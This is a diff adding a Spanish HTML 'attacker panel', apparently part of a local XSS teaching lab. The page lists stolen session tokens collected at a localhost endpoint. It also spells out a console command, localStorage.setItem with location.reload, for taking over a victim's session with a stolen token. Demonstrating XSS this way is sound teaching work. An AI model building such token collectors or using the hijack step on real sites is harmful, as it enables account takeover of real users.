@@ -1,0 +1,61 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+  <meta charset="UTF-8">
+  <title>Panel del atacante</title>
+  <style>
+    body { background: #f7f9fb; color: #1f2a37; font-family: ui-monospace, Consolas, monospace; margin: 0; padding: 24px; }
+    h1 { color: #c0392b; margin: 0 0 4px; }
+    .sub { color: #68727f; margin-bottom: 24px; }
+    table { width: 100%; border-collapse: collapse; background: #fff; border: 1px solid #dde3ea; border-radius: 8px; table-layout: auto; }
+    th, td { text-align: left; padding: 10px; border-bottom: 1px solid #eef1f5; vertical-align: top; }
+    th { color: #68727f; font-weight: normal; white-space: nowrap; }
+    /* La hora se mantiene en una sola línea; solo el token y el origen se parten si son largos. */
+    td.hora { white-space: nowrap; width: 1%; }
+    td.token, td.origen { word-break: break-all; }
+    .token { color: #166534; font-weight: bold; }
+    .vacio { color: #9aa6b2; margin-top: 30px; }
+    .pulso { display: inline-block; width: 10px; height: 10px; border-radius: 50%; background: #1e824c; margin-right: 8px; animation: p 1s infinite; vertical-align: middle; }
+    @keyframes p { 50% { opacity: .3; } }
+  </style>
+</head>
+<body>
+<h1>Panel del atacante</h1>
+<p class="sub"><span class="pulso"></span>Escuchando en http://localhost:9090/recolectar, esperando tokens robados.</p>
+<p class="sub">Para usar un token robado: en el sitio de la víctima, abre la consola (F12, pestaña Console) y ejecuta
+  <code>localStorage.setItem('token','&lt;token&gt;'); location.reload()</code>.</p>
+
+<table>
+  <thead><tr><th>Hora</th><th>Token robado</th><th>Origen</th></tr></thead>
+  <tbody id="cuerpo"></tbody>
+</table>
+<p class="vacio" id="vacio">Aún no llega nada. Ejecuta el XSS en el muro vulnerable.</p>
+
+<script>
+  async function cargar() {
+    try {
+      const botin = await (await fetch('/api/botin')).json();
+      document.getElementById('vacio').style.display = botin.length ? 'none' : 'block';
+      const cuerpo = document.getElementById('cuerpo');
+      cuerpo.innerHTML = '';
+      for (const b of botin) {
+        const tr = document.createElement('tr');
+        const campos = [['hora', b.hora], ['token', b.token], ['origen', b.origen]];
+        for (const [clase, valor] of campos) {
+          const td = document.createElement('td');
+          td.className = clase;
+          // Se usa textContent para que el contenido recibido nunca se interprete como HTML.
+          td.textContent = valor;
+          tr.appendChild(td);
+        }
+        cuerpo.appendChild(tr);
+      }
+    } catch (e) {
+      // El servidor todavía no responde; se reintenta en el siguiente ciclo.
+    }
+  }
+  setInterval(cargar, 1500);
+  cargar();
+</script>
+</body>
+</html>
